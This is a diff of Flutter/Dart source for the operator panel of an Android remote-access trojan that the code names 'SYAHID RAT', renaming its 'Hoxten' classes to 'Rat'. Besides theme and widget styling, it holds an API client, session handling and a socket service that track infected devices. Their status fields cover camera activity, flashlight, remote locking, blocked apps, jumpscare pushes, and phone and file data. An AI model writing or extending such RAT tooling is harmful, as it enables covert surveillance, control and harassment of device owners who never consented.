@@ -28,12 +28,12 @@ import 'urlpanel/constants.dart';
 
 
 
-class HoxtenApiClient {
-  HoxtenApiClient({String? baseUrl}) : _override = baseUrl;
+class RatApiClient {
+  RatApiClient({String? baseUrl}) : _override = baseUrl;
 
   final String? _override;
 
-  String get _base => _override ?? HoxtenApiConfig.baseUrl;
+  String get _base => _override ?? RatApiConfig.baseUrl;
 
   Uri _uri(String path) => Uri.parse('$_base$path');
 
@@ -73,7 +73,7 @@ class HoxtenApiClient {
         )
         .timeout(const Duration(seconds: 15));
     if (res.statusCode >= 400) {
-      throw HoxtenApiException('Request gagal (${res.statusCode})', statusCode: res.statusCode);
+      throw RatApiException('Request gagal (${res.statusCode})', statusCode: res.statusCode);
     }
     return jsonDecode(res.body);
   }
@@ -100,7 +100,7 @@ class HoxtenApiClient {
       try {
         data = jsonDecode(res.body) as Map<String, dynamic>;
       } catch (_) {}
-      throw HoxtenApiException(
+      throw RatApiException(
         data['error']?.toString() ?? 'Download gagal (${res.statusCode})',
         statusCode: res.statusCode,
       );
@@ -116,7 +116,7 @@ class HoxtenApiClient {
       data = {'error': res.body.isEmpty ? 'Server error' : res.body};
     }
     if (res.statusCode >= 400) {
-      throw HoxtenApiException(
+      throw RatApiException(
         data['error']?.toString() ?? 'Request gagal (${res.statusCode})',
         statusCode: res.statusCode,
       );
@@ -125,8 +125,8 @@ class HoxtenApiClient {
   }
 }
 
-class HoxtenApiException implements Exception {
-  HoxtenApiException(this.message, {this.statusCode});
+class RatApiException implements Exception {
+  RatApiException(this.message, {this.statusCode});
   final String message;
   final int? statusCode;
 
@@ -134,9 +134,9 @@ class HoxtenApiException implements Exception {
   String toString() => message;
 }
 
-class HoxtenApiConfig {
+class RatApiConfig {
   static const String _buildOverride = String.fromEnvironment('SYNC_API_URL');
-  static const _cacheKey = 'hoxten_rat_unified_url';
+  static const _cacheKey = 'rat_unified_url';
 
   static String _baseUrl = '';
   static bool _ready = false;
@@ -182,8 +182,8 @@ class HoxtenApiConfig {
 
 
 
-class HoxtenDeviceStatus {
-  const HoxtenDeviceStatus({
+class RatDeviceStatus {
+  const RatDeviceStatus({
     this.flashlight = false,
     this.cameraActive = false,
     this.deviceLocked = false,
@@ -229,10 +229,10 @@ class HoxtenDeviceStatus {
   final int jumpscare2Duration;
   final String currentTheme;
 
-  factory HoxtenDeviceStatus.fromJson(Map<String, dynamic>? json) {
-    if (json == null) return const HoxtenDeviceStatus();
+  factory RatDeviceStatus.fromJson(Map<String, dynamic>? json) {
+    if (json == null) return const RatDeviceStatus();
     final blocked = json['blockedApps'];
-    return HoxtenDeviceStatus(
+    return RatDeviceStatus(
       flashlight: json['flashlight'] == true,
       cameraActive: json['cameraActive'] == true,
       deviceLocked: json['deviceLocked'] == true,
@@ -257,7 +257,7 @@ class HoxtenDeviceStatus {
     );
   }
 
-  HoxtenDeviceStatus copyWith({
+  RatDeviceStatus copyWith({
     bool? flashlight,
     bool? cameraActive,
     bool? deviceLocked,
@@ -280,7 +280,7 @@ class HoxtenDeviceStatus {
     int? jumpscare2Duration,
     String? currentTheme,
   }) {
-    return HoxtenDeviceStatus(
+    return RatDeviceStatus(
       flashlight: flashlight ?? this.flashlight,
       cameraActive: cameraActive ?? this.cameraActive,
       deviceLocked: deviceLocked ?? this.deviceLocked,
@@ -306,8 +306,8 @@ class HoxtenDeviceStatus {
   }
 }
 
-class HoxtenDeviceModel {
-  const HoxtenDeviceModel({
+class RatDeviceModel {
+  const RatDeviceModel({
     required this.id,
     required this.name,
     required this.connectedAt,
@@ -327,11 +327,11 @@ class HoxtenDeviceModel {
   final bool charging;
   final String androidVersion;
   final int sdkVersion;
-  final HoxtenDeviceStatus status;
+  final RatDeviceStatus status;
 
-  factory HoxtenDeviceModel.fromJson(Map<String, dynamic> json) {
+  factory RatDeviceModel.fromJson(Map<String, dynamic> json) {
     final info = json['info'] as Map<String, dynamic>? ?? {};
-    return HoxtenDeviceModel(
+    return RatDeviceModel(
       id: json['id']?.toString() ?? '',
       name: json['name']?.toString() ?? 'Unknown',
       connectedAt: json['connectedAt']?.toString() ?? '',
@@ -340,17 +340,17 @@ class HoxtenDeviceModel {
       charging: info['charging'] == true,
       androidVersion: info['androidVersion']?.toString() ?? '?',
       sdkVersion: (info['sdkVersion'] as num?)?.toInt() ?? -1,
-      status: HoxtenDeviceStatus.fromJson(json['status'] as Map<String, dynamic>?),
+      status: RatDeviceStatus.fromJson(json['status'] as Map<String, dynamic>?),
     );
   }
 
-  HoxtenDeviceModel copyWith({
+  RatDeviceModel copyWith({
     String? name,
     int? battery,
     bool? charging,
-    HoxtenDeviceStatus? status,
+    RatDeviceStatus? status,
   }) {
-    return HoxtenDeviceModel(
+    return RatDeviceModel(
       id: id,
       name: name ?? this.name,
       connectedAt: connectedAt,
@@ -457,20 +457,20 @@ abstract final class DevicePayload {
 
 
 
-HoxtenAuthService? _sharedHoxtenAuth;
+RatAuthService? _sharedRatAuth;
 
-Future<String> ensureHoxtenSession({bool forceRefresh = false}) async {
-  _sharedHoxtenAuth ??= HoxtenAuthService();
-  return _sharedHoxtenAuth!.ensureSession(forceRefresh: forceRefresh);
+Future<String> ensureRatSession({bool forceRefresh = false}) async {
+  _sharedRatAuth ??= RatAuthService();
+  return _sharedRatAuth!.ensureSession(forceRefresh: forceRefresh);
 }
 
-class HoxtenAuthService extends ChangeNotifier {
-  HoxtenAuthService({HoxtenApiClient? api}) : _api = api ?? HoxtenApiClient();
+class RatAuthService extends ChangeNotifier {
+  RatAuthService({RatApiClient? api}) : _api = api ?? RatApiClient();
 
-  final HoxtenApiClient _api;
+  final RatApiClient _api;
 
-  static const _tokenKey = 'hoxten_sync_token';
-  static const _deviceKey = 'hoxten_panel_device_id';
+  static const _tokenKey = 'rat_sync_token';
+  static const _deviceKey = 'rat_panel_device_id';
 
   String? token;
   String? uid;
@@ -493,7 +493,7 @@ class HoxtenAuthService extends ChangeNotifier {
     final prefs = await SharedPreferences.getInstance();
     var id = prefs.getString(_deviceKey);
     if (id != null && id.isNotEmpty) return id;
-    id = 'hoxten_panel_web_' + DateTime.now().millisecondsSinceEpoch.toString();
+    id = 'rat_panel_web_' + DateTime.now().millisecondsSinceEpoch.toString();
     await prefs.setString(_deviceKey, id);
     return id;
   }
@@ -503,7 +503,7 @@ class HoxtenAuthService extends ChangeNotifier {
     if (server.isEmpty) {
       throw Exception('SYAHID RAT server belum tersedia — cek koneksi internet');
     }
-    HoxtenApiConfig.applyRemoteUrl(server);
+    RatApiConfig.applyRemoteUrl(server);
 
     final prefs = await SharedPreferences.getInstance();
     if (forceRefresh) {
@@ -557,8 +557,8 @@ class HoxtenAuthService extends ChangeNotifier {
       username = user;
       await prefs.setString('key', freshKey);
       await prefs.setString(_tokenKey, freshKey);
-      await prefs.setString('hoxten_uid', uid!);
-      await prefs.setString('hoxten_username', username!);
+      await prefs.setString('rat_uid', uid!);
+      await prefs.setString('rat_username', username!);
       return freshKey;
     } catch (e) {
       lastError = e.toString().replaceFirst('Exception: ', '');
@@ -581,18 +581,18 @@ class HoxtenAuthService extends ChangeNotifier {
     uid = null;
     username = null;
     await prefs.remove(_tokenKey);
-    await prefs.remove('hoxten_uid');
-    await prefs.remove('hoxten_username');
+    await prefs.remove('rat_uid');
+    await prefs.remove('rat_username');
     notifyListeners();
   }
 }
 
-class HoxtenSocketService extends ChangeNotifier {
+class RatSocketService extends ChangeNotifier {
   io.Socket? _socket;
   String? _token;
   String? _sessToken;
   String? get commandToken => _sessToken;
-  List<HoxtenDeviceModel> devices = [];
+  List<RatDeviceModel> devices = [];
   bool connected = false;
   bool _closed = false;
   int _socketGen = 0;
@@ -613,7 +613,7 @@ class HoxtenSocketService extends ChangeNotifier {
   final Map<String, dynamic> phoneByDevice = {};
   final Map<String, List<Map<String, dynamic>>> filesByDevice = {};
 
-  HoxtenDeviceModel? get selectedDevice {
+  RatDeviceModel? get selectedDevice {
     if (selectedDeviceId == null) return null;
     try {
       return devices.firstWhere((d) => d.id == selectedDeviceId);
@@ -649,7 +649,7 @@ class HoxtenSocketService extends ChangeNotifier {
   }
 
   /// Update status lokal (optimistic) â€” dipertahankan saat merge `devices:update`.
-  void patchDeviceStatus(String deviceId, HoxtenDeviceStatus Function(HoxtenDeviceStatus current) mutate) {
+  void patchDeviceStatus(String deviceId, RatDeviceStatus Function(RatDeviceStatus current) mutate) {
     if (_closed) return;
     final index = devices.indexWhere((d) => d.id == deviceId);
     if (index < 0) return;
@@ -874,7 +874,7 @@ class HoxtenSocketService extends ChangeNotifier {
     if (_closed) return;
     if (fromGen != null && fromGen != _socketGen) return;
     try {
-      final fresh = await ensureHoxtenSession(forceRefresh: true);
+      final fresh = await ensureRatSession(forceRefresh: true);
       if (_closed) return;
       connect(fresh);
     } catch (e) {
@@ -891,10 +891,10 @@ class HoxtenSocketService extends ChangeNotifier {
     final previous = {for (final d in devices) d.id: d};
 
     devices = data.whereType<Map>().map((raw) {
-      final incoming = HoxtenDeviceModel.fromJson(Map<String, dynamic>.from(raw));
+      final incoming = RatDeviceModel.fromJson(Map<String, dynamic>.from(raw));
       final local = previous[incoming.id];
       if (local == null) return incoming;
-      return incoming.copyWith(status: _mergeHoxtenDeviceStatus(local.status, incoming.status));
+      return incoming.copyWith(status: _mergeRatDeviceStatus(local.status, incoming.status));
     }).toList();
     if (selectedDeviceId != null && !devices.any((d) => d.id == selectedDeviceId)) {
       selectedDeviceId = null;
@@ -903,7 +903,7 @@ class HoxtenSocketService extends ChangeNotifier {
   }
 
   /// Sama seperti merge di HTML `dashboard.html` pada event `devices:update`.
-  static HoxtenDeviceStatus _mergeHoxtenDeviceStatus(HoxtenDeviceStatus local, HoxtenDeviceStatus incoming) {
+  static RatDeviceStatus _mergeRatDeviceStatus(RatDeviceStatus local, RatDeviceStatus incoming) {
     var status = incoming;
 
     if (local.jumpscareUrl.isNotEmpty && incoming.jumpscareUrl.isEmpty) {
@@ -993,7 +993,7 @@ class HoxtenSocketService extends ChangeNotifier {
 
 
 
-class HoxtenColors {
+class RatColors {
   // Background & surface (Neo-Brutalism cream/putih)
   static const bg = Color(0xFFF4F4F0);
   static const card = Color(0xFFFFFFFF);
@@ -1020,14 +1020,14 @@ class HoxtenColors {
   static const dashTextMuted = Color(0xFF444444);
 }
 
-class HoxtenRadius {
+class RatRadius {
   static const sm = 12.0;
   static const md = 18.0;
   static const lg = 24.0;
   static const xl = 28.0;
 }
 
-class HoxtenMotion {
+class RatMotion {
   static const fast = Duration(milliseconds: 200);
   static const normal = Duration(milliseconds: 320);
   static const slow = Duration(milliseconds: 480);
@@ -1035,52 +1035,52 @@ class HoxtenMotion {
   static const spring = Curves.easeOutBack;
 }
 
-class HoxtenAppTheme {
-  static ThemeData HoxtenDark() {
+class RatAppTheme {
+  static ThemeData RatDark() {
     final base = ThemeData(
       useMaterial3: true,
       brightness: Brightness.light,
-      scaffoldBackgroundColor: HoxtenThemeColors.b0,
+      scaffoldBackgroundColor: RatThemeColors.b0,
       colorScheme: const ColorScheme.light(
-        primary: HoxtenThemeColors.blue,
-        secondary: HoxtenThemeColors.cyan,
-        surface: HoxtenThemeColors.b2,
-        error: HoxtenThemeColors.red,
-        onSurface: HoxtenThemeColors.t0,
+        primary: RatThemeColors.blue,
+        secondary: RatThemeColors.cyan,
+        surface: RatThemeColors.b2,
+        error: RatThemeColors.red,
+        onSurface: RatThemeColors.t0,
       ),
       splashFactory: NoSplash.splashFactory,
     );
 
-    final textTheme = HoxtenThemeTypography.textTheme(base.textTheme).apply(
-      bodyColor: HoxtenThemeColors.t0,
-      displayColor: HoxtenThemeColors.t0,
+    final textTheme = RatThemeTypography.textTheme(base.textTheme).apply(
+      bodyColor: RatThemeColors.t0,
+      displayColor: RatThemeColors.t0,
     );
 
     return base.copyWith(
       textTheme: textTheme,
       appBarTheme: AppBarTheme(
-        backgroundColor: HoxtenThemeColors.b1,
+        backgroundColor: RatThemeColors.b1,
         elevation: 0,
         scrolledUnderElevation: 0,
         centerTitle: true,
-        foregroundColor: HoxtenThemeColors.t0,
+        foregroundColor: RatThemeColors.t0,
         shape: const Border(
           bottom: BorderSide(color: Color(0xFF000000), width: 4),
         ),
-        titleTextStyle: HoxtenThemeTypography.logo(
+        titleTextStyle: RatThemeTypography.logo(
           fontSize: 15,
           letterSpacing: 3.5,
-          color: HoxtenThemeColors.t0,
+          color: RatThemeColors.t0,
         ),
         iconTheme: const IconThemeData(color: Color(0xFF000000), size: 20),
       ),
       inputDecorationTheme: InputDecorationTheme(
         filled: true,
-        fillColor: HoxtenThemeColors.b1,
-        hintStyle: HoxtenThemeTypography.fieldHint(
+        fillColor: RatThemeColors.b1,
+        hintStyle: RatThemeTypography.fieldHint(
           color: const Color(0xFF888888),
         ),
-        labelStyle: HoxtenThemeTypography.tag(
+        labelStyle: RatThemeTypography.tag(
           fontSize: 9,
           color: const Color(0xFF444444),
         ),
@@ -1102,9 +1102,9 @@ class HoxtenAppTheme {
       filledButtonTheme: FilledButtonThemeData(
         style: FilledButton.styleFrom(
           elevation: 0,
-          backgroundColor: HoxtenThemeColors.blue,
+          backgroundColor: RatThemeColors.blue,
           foregroundColor: Colors.white,
-          textStyle: HoxtenThemeTypography.button(),
+          textStyle: RatThemeTypography.button(),
           padding: const EdgeInsets.symmetric(horizontal: 20, vertical: 14),
           shape: RoundedRectangleBorder(
             borderRadius: BorderRadius.circular(6),
@@ -1114,18 +1114,18 @@ class HoxtenAppTheme {
       ),
       textButtonTheme: TextButtonThemeData(
         style: TextButton.styleFrom(
-          foregroundColor: HoxtenThemeColors.t0,
-          textStyle: HoxtenThemeTypography.bodySmall(
+          foregroundColor: RatThemeColors.t0,
+          textStyle: RatThemeTypography.bodySmall(
             color: const Color(0xFF000000),
           ),
         ),
       ),
       dialogTheme: DialogThemeData(
-        backgroundColor: HoxtenThemeColors.b1,
-        titleTextStyle: HoxtenThemeTypography.title(
+        backgroundColor: RatThemeColors.b1,
+        titleTextStyle: RatThemeTypography.title(
           color: const Color(0xFF000000),
         ),
-        contentTextStyle: HoxtenThemeTypography.body(
+        contentTextStyle: RatThemeTypography.body(
           color: const Color(0xFF000000),
         ),
         shape: RoundedRectangleBorder(
@@ -1134,13 +1134,13 @@ class HoxtenAppTheme {
         ),
       ),
       navigationBarTheme: NavigationBarThemeData(
-        height: HoxtenThemeColors.navHeight,
+        height: RatThemeColors.navHeight,
         elevation: 0,
-        backgroundColor: HoxtenThemeColors.b1,
+        backgroundColor: RatThemeColors.b1,
         indicatorColor: const Color(0xFFFFD600),
         labelTextStyle: WidgetStateProperty.resolveWith((states) {
           final selected = states.contains(WidgetState.selected);
-          return HoxtenThemeTypography.navLabel(
+          return RatThemeTypography.navLabel(
             active: selected,
             color: const Color(0xFF000000),
           );
@@ -1158,7 +1158,7 @@ class HoxtenAppTheme {
       snackBarTheme: SnackBarThemeData(
         behavior: SnackBarBehavior.floating,
         backgroundColor: const Color(0xFFFFD600),
-        contentTextStyle: HoxtenThemeTypography.bodySmall(
+        contentTextStyle: RatThemeTypography.bodySmall(
           color: const Color(0xFF000000),
         ),
         shape: RoundedRectangleBorder(
@@ -1169,11 +1169,11 @@ class HoxtenAppTheme {
     );
   }
 
-  static ThemeData dark() => HoxtenDark();
-  static ThemeData light() => HoxtenDark();
+  static ThemeData dark() => RatDark();
+  static ThemeData light() => RatDark();
 }
-abstract final class HoxtenTypography {
-  static const fontFamily = HoxtenThemeTypography.fontFamily;
+abstract final class RatTypography {
+  static const fontFamily = RatThemeTypography.fontFamily;
 
   static TextStyle _base({
     required double size,
@@ -1183,7 +1183,7 @@ abstract final class HoxtenTypography {
     Color? color,
     List<Shadow>? shadows,
   }) {
-    return HoxtenThemeTypography.style(
+    return RatThemeTypography.style(
       fontSize: size,
       fontWeight: weight,
       letterSpacing: letterSpacing,
@@ -1199,16 +1199,16 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w600,
       letterSpacing: 0.6,
       height: 1.1,
-      color: color ?? HoxtenColors.dashAccent,
+      color: color ?? RatColors.dashAccent,
       shadows: shadow != null ? [Shadow(color: shadow.withValues(alpha: 0.35), blurRadius: 12)] : null,
     );
   }
 
   static TextStyle brandLogo({double size = 28, Color? color, Color? shadow}) {
-    return HoxtenThemeTypography.logo(
+    return RatThemeTypography.logo(
       fontSize: size,
       letterSpacing: size >= 28 ? 3 : 2,
-      color: color ?? HoxtenColors.dashAccent,
+      color: color ?? RatColors.dashAccent,
     ).copyWith(
       height: 1,
       shadows: shadow != null ? [Shadow(color: shadow.withValues(alpha: 0.35), blurRadius: 12)] : null,
@@ -1221,7 +1221,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w700,
       letterSpacing: 0.4,
       height: 1,
-      color: active ? HoxtenColors.dashAccent : HoxtenColors.dashTextMuted,
+      color: active ? RatColors.dashAccent : RatColors.dashTextMuted,
     );
   }
 
@@ -1230,7 +1230,7 @@ abstract final class HoxtenTypography {
       size: 10,
       weight: FontWeight.w600,
       letterSpacing: 0.8,
-      color: HoxtenColors.dashText.withValues(alpha: 0.7),
+      color: RatColors.dashText.withValues(alpha: 0.7),
     );
   }
 
@@ -1240,7 +1240,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w600,
       letterSpacing: 0.3,
       height: 1.2,
-      color: light ? const Color(0xFF5C2440) : HoxtenColors.text,
+      color: light ? const Color(0xFF5C2440) : RatColors.text,
     );
   }
 
@@ -1250,7 +1250,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w400,
       letterSpacing: 0.2,
       height: 1.4,
-      color: light ? HoxtenColors.dashTextMuted : HoxtenColors.textMuted,
+      color: light ? RatColors.dashTextMuted : RatColors.textMuted,
     );
   }
 
@@ -1270,7 +1270,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w400,
       letterSpacing: 0.1,
       height: 1.45,
-      color: HoxtenColors.dashText.withValues(alpha: 0.82),
+      color: RatColors.dashText.withValues(alpha: 0.82),
     );
   }
 
@@ -1290,7 +1290,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w500,
       letterSpacing: 0.2,
       height: 1.3,
-      color: HoxtenColors.dashTextMuted,
+      color: RatColors.dashTextMuted,
     );
   }
 
@@ -1300,7 +1300,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w600,
       letterSpacing: 1.2,
       height: 1.2,
-      color: color ?? HoxtenColors.dashText.withValues(alpha: 0.75),
+      color: color ?? RatColors.dashText.withValues(alpha: 0.75),
     );
   }
 
@@ -1310,7 +1310,7 @@ abstract final class HoxtenTypography {
       weight: FontWeight.w500,
       letterSpacing: 0.2,
       height: 1.3,
-      color: HoxtenColors.dashText,
+      color: RatColors.dashText,
     );
   }
 
@@ -1318,19 +1318,19 @@ abstract final class HoxtenTypography {
     return _base(
       size: 13,
       weight: FontWeight.w500,
-      color: HoxtenColors.dashText.withValues(alpha: 0.85),
+      color: RatColors.dashText.withValues(alpha: 0.85),
     );
   }
 
   static TextTheme apply(TextTheme base) {
-    return HoxtenThemeTypography.textTheme(base).apply(
-      bodyColor: HoxtenColors.dashText,
+    return RatThemeTypography.textTheme(base).apply(
+      bodyColor: RatColors.dashText,
       displayColor: const Color(0xFF5C2440),
     );
   }
 }
 
-abstract final class HoxtenThemeColors {
+abstract final class RatThemeColors {
   // Warna utama
   static const accent = Color(0xFF2979FF);   // biru
   static const accent2 = Color(0xFFFFD600);  // kuning
@@ -1373,7 +1373,7 @@ abstract final class HoxtenThemeColors {
   static const radius = 6.0;   // tegas (bukan 16)
 }
 
-abstract final class HoxtenThemeTypography {
+abstract final class RatThemeTypography {
   static const fontFamily = 'Orbitron';
 
   static TextStyle style({
@@ -1419,7 +1419,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w800,
         letterSpacing: 2,
         height: 1.1,
-        color: color ?? HoxtenThemeColors.t0,
+        color: color ?? RatThemeColors.t0,
       );
 
   static TextStyle headline({Color? color}) => style(
@@ -1427,7 +1427,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w700,
         letterSpacing: 1.5,
         height: 1.15,
-        color: color ?? HoxtenThemeColors.t0,
+        color: color ?? RatThemeColors.t0,
       );
 
   static TextStyle title({Color? color}) => style(
@@ -1435,7 +1435,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w600,
         letterSpacing: 1.2,
         height: 1.2,
-        color: color ?? HoxtenThemeColors.t0,
+        color: color ?? RatThemeColors.t0,
       );
 
   static TextStyle body({Color? color}) => style(
@@ -1443,7 +1443,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w500,
         letterSpacing: 0.6,
         height: 1.45,
-        color: color ?? HoxtenThemeColors.t1,
+        color: color ?? RatThemeColors.t1,
       );
 
   static TextStyle bodySmall({Color? color}) => style(
@@ -1451,7 +1451,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w500,
         letterSpacing: 0.5,
         height: 1.4,
-        color: color ?? HoxtenThemeColors.t2,
+        color: color ?? RatThemeColors.t2,
       );
 
   static TextStyle tag({Color? color, double fontSize = 10}) => style(
@@ -1459,7 +1459,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w600,
         letterSpacing: 2.2,
         height: 1.2,
-        color: color ?? HoxtenThemeColors.t2,
+        color: color ?? RatThemeColors.t2,
       );
 
   static TextStyle caption({Color? color}) => style(
@@ -1467,7 +1467,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w500,
         letterSpacing: 1.8,
         height: 1.3,
-        color: color ?? HoxtenThemeColors.t2,
+        color: color ?? RatThemeColors.t2,
       );
 
   static TextStyle button({Color? color}) => style(
@@ -1483,7 +1483,7 @@ abstract final class HoxtenThemeTypography {
         fontWeight: active ? FontWeight.w700 : FontWeight.w500,
         letterSpacing: active ? 1.2 : 0.8,
         height: 1.1,
-        color: color ?? (active ? HoxtenThemeColors.cyan : HoxtenThemeColors.t2),
+        color: color ?? (active ? RatThemeColors.cyan : RatThemeColors.t2),
       );
 
   static TextStyle field({Color? color}) => style(
@@ -1491,21 +1491,21 @@ abstract final class HoxtenThemeTypography {
         fontWeight: FontWeight.w500,
         letterSpacing: 0.8,
         height: 1.35,
-        color: color ?? HoxtenThemeColors.t0,
+        color: color ?? RatThemeColors.t0,
       );
 
   static TextStyle fieldHint({Color? color}) => style(
         fontSize: 12,
         fontWeight: FontWeight.w400,
         letterSpacing: 1,
-        color: color ?? HoxtenThemeColors.t2,
+        color: color ?? RatThemeColors.t2,
       );
 
   static TextStyle price({Color? color}) => style(
         fontSize: 18,
         fontWeight: FontWeight.w700,
         letterSpacing: 1.5,
-        color: color ?? HoxtenThemeColors.cyan,
+        color: color ?? RatThemeColors.cyan,
       );
 
   static TextTheme textTheme([TextTheme? base]) {
@@ -1518,8 +1518,8 @@ abstract final class HoxtenThemeTypography {
       headlineMedium: title().copyWith(fontSize: 18),
       headlineSmall: title(),
       titleLarge: title(),
-      titleMedium: body().copyWith(fontWeight: FontWeight.w600, color: HoxtenThemeColors.t0),
-      titleSmall: bodySmall().copyWith(fontWeight: FontWeight.w600, color: HoxtenThemeColors.t0),
+      titleMedium: body().copyWith(fontWeight: FontWeight.w600, color: RatThemeColors.t0),
+      titleSmall: bodySmall().copyWith(fontWeight: FontWeight.w600, color: RatThemeColors.t0),
       bodyLarge: body(),
       bodyMedium: bodySmall(),
       bodySmall: caption(),
@@ -1527,14 +1527,14 @@ abstract final class HoxtenThemeTypography {
       labelMedium: tag(fontSize: 9),
       labelSmall: caption().copyWith(fontSize: 9, letterSpacing: 1.5),
     ).apply(
-      bodyColor: HoxtenThemeColors.t1,
-      displayColor: HoxtenThemeColors.t0,
+      bodyColor: RatThemeColors.t1,
+      displayColor: RatThemeColors.t0,
       fontFamily: fontFamily,
     );
   }
 }
 
-void showHoxtenToast(
+void showRatToast(
   BuildContext context, {
   required String title,
   required String message,
@@ -1543,7 +1543,7 @@ void showHoxtenToast(
   final overlay = Overlay.of(context);
   late OverlayEntry entry;
   entry = OverlayEntry(
-    builder: (ctx) => _HoxtenToast(
+    builder: (ctx) => _RatToast(
       title: title,
       message: message,
       success: success,
@@ -1553,8 +1553,8 @@ void showHoxtenToast(
   overlay.insert(entry);
 }
 
-class _HoxtenToast extends StatefulWidget {
-  const _HoxtenToast({
+class _RatToast extends StatefulWidget {
+  const _RatToast({
     required this.title,
     required this.message,
     required this.success,
@@ -1567,10 +1567,10 @@ class _HoxtenToast extends StatefulWidget {
   final VoidCallback onDismiss;
 
   @override
-  State<_HoxtenToast> createState() => _HoxtenToastState();
+  State<_RatToast> createState() => _RatToastState();
 }
 
-class _HoxtenToastState extends State<_HoxtenToast>
+class _RatToastState extends State<_RatToast>
     with SingleTickerProviderStateMixin {
   late final AnimationController _ctrl;
   Timer? _timer;
@@ -1616,7 +1616,7 @@ class _HoxtenToastState extends State<_HoxtenToast>
               child: Container(
                 padding: const EdgeInsets.fromLTRB(16, 13, 16, 13),
                 decoration: BoxDecoration(
-                  color: HoxtenThemeColors.b1,
+                  color: RatThemeColors.b1,
                   borderRadius: BorderRadius.circular(6),
                   border:
                       Border.all(color: const Color(0xFF000000), width: 4),
@@ -1651,7 +1651,7 @@ class _HoxtenToastState extends State<_HoxtenToast>
                         children: [
                           Text(
                             widget.title,
-                            style: HoxtenThemeTypography.tag(
+                            style: RatThemeTypography.tag(
                               fontSize: 11,
                               color: const Color(0xFF000000),
                             ),
@@ -1659,7 +1659,7 @@ class _HoxtenToastState extends State<_HoxtenToast>
                           const SizedBox(height: 3),
                           Text(
                             widget.message,
-                            style: HoxtenThemeTypography.bodySmall(
+                            style: RatThemeTypography.bodySmall(
                               color: const Color(0xFF444444),
                             ),
                           ),
@@ -1677,8 +1677,8 @@ class _HoxtenToastState extends State<_HoxtenToast>
   }
 }
 
-class HoxtenCard extends StatelessWidget {
-  const HoxtenCard({
+class RatCard extends StatelessWidget {
+  const RatCard({
     super.key,
     required this.child,
     this.padding = const EdgeInsets.all(18),
@@ -1698,7 +1698,7 @@ class HoxtenCard extends StatelessWidget {
     final card = Container(
       decoration: BoxDecoration(
         borderRadius: BorderRadius.circular(8),
-        color: HoxtenThemeColors.b1,
+        color: RatThemeColors.b1,
         border: Border.all(
           color: selected ? const Color(0xFF2979FF) : const Color(0xFF000000),
           width: selected ? 4 : 3,
@@ -1758,8 +1758,8 @@ class HoxtenCard extends StatelessWidget {
   }
 }
 
-class HoxtenSheetChrome extends StatelessWidget {
-  const HoxtenSheetChrome({
+class RatSheetChrome extends StatelessWidget {
+  const RatSheetChrome({
     super.key,
     required this.child,
     this.topRadius = true,
@@ -1784,7 +1784,7 @@ class HoxtenSheetChrome extends StatelessWidget {
     return Container(
       padding: padding,
       decoration: BoxDecoration(
-        color: HoxtenThemeColors.b1,
+        color: RatThemeColors.b1,
         borderRadius: topRadius
             ? const BorderRadius.vertical(top: Radius.circular(12))
             : BorderRadius.circular(10),
@@ -1801,8 +1801,8 @@ class HoxtenSheetChrome extends StatelessWidget {
     );
   }
 }
-class HoxtenSectionLabel extends StatelessWidget {
-  const HoxtenSectionLabel(this.text, {super.key});
+class RatSectionLabel extends StatelessWidget {
+  const RatSectionLabel(this.text, {super.key});
 
   final String text;
 
@@ -1814,11 +1814,11 @@ class HoxtenSectionLabel extends StatelessWidget {
         children: [
           Text(
             text.toUpperCase(),
-            style: HoxtenThemeTypography.style(
+            style: RatThemeTypography.style(
               fontSize: 11,
               fontWeight: FontWeight.w600,
               letterSpacing: 3,
-              color: HoxtenThemeColors.t1,
+              color: RatThemeColors.t1,
             ),
           ),
           const SizedBox(width: 10),
@@ -1828,7 +1828,7 @@ class HoxtenSectionLabel extends StatelessWidget {
               decoration: BoxDecoration(
                 gradient: LinearGradient(
                   colors: [
-                    HoxtenThemeColors.blue.withValues(alpha: 0.22),
+                    RatThemeColors.blue.withValues(alpha: 0.22),
                     Colors.transparent,
                   ],
                 ),
@@ -1860,8 +1860,8 @@ class _FadeSlideInState extends State<FadeSlideIn> with SingleTickerProviderStat
   @override
   void initState() {
     super.initState();
-    _ctrl = AnimationController(vsync: this, duration: HoxtenMotion.normal);
-    _fade = CurvedAnimation(parent: _ctrl, curve: HoxtenMotion.curve);
+    _ctrl = AnimationController(vsync: this, duration: RatMotion.normal);
+    _fade = CurvedAnimation(parent: _ctrl, curve: RatMotion.curve);
     _slide = Tween<Offset>(begin: Offset(0, widget.offsetY / 100), end: Offset.zero).animate(_fade);
     Future<void>.delayed(widget.delay, () {
       if (mounted) _ctrl.forward();
@@ -1913,7 +1913,7 @@ class DashCard extends StatelessWidget {
       padding: padding,
       decoration: BoxDecoration(
         borderRadius: BorderRadius.circular(8),
-        color: HoxtenThemeColors.b1,
+        color: RatThemeColors.b1,
         border: Border.all(color: const Color(0xFF000000), width: 3),
         boxShadow: const [
           BoxShadow(
@@ -1953,7 +1953,7 @@ class ElegantCard extends StatelessWidget {
   final bool accent;
   final VoidCallback? onTap;
 
-  static const surface = HoxtenThemeColors.b1;
+  static const surface = RatThemeColors.b1;
 
   @override
   Widget build(BuildContext context) {
@@ -2024,18 +2024,18 @@ class SectionLabel extends StatelessWidget {
           height: 40,
           decoration: BoxDecoration(
             borderRadius: BorderRadius.circular(12),
-            color: HoxtenColors.dashAccent.withValues(alpha: 0.07),
-            border: Border.all(color: HoxtenColors.dashAccent.withValues(alpha: 0.14)),
+            color: RatColors.dashAccent.withValues(alpha: 0.07),
+            border: Border.all(color: RatColors.dashAccent.withValues(alpha: 0.14)),
           ),
-          child: Icon(icon, color: HoxtenColors.dashAccent, size: 20),
+          child: Icon(icon, color: RatColors.dashAccent, size: 20),
         ),
         const SizedBox(width: 12),
         Expanded(
           child: Column(
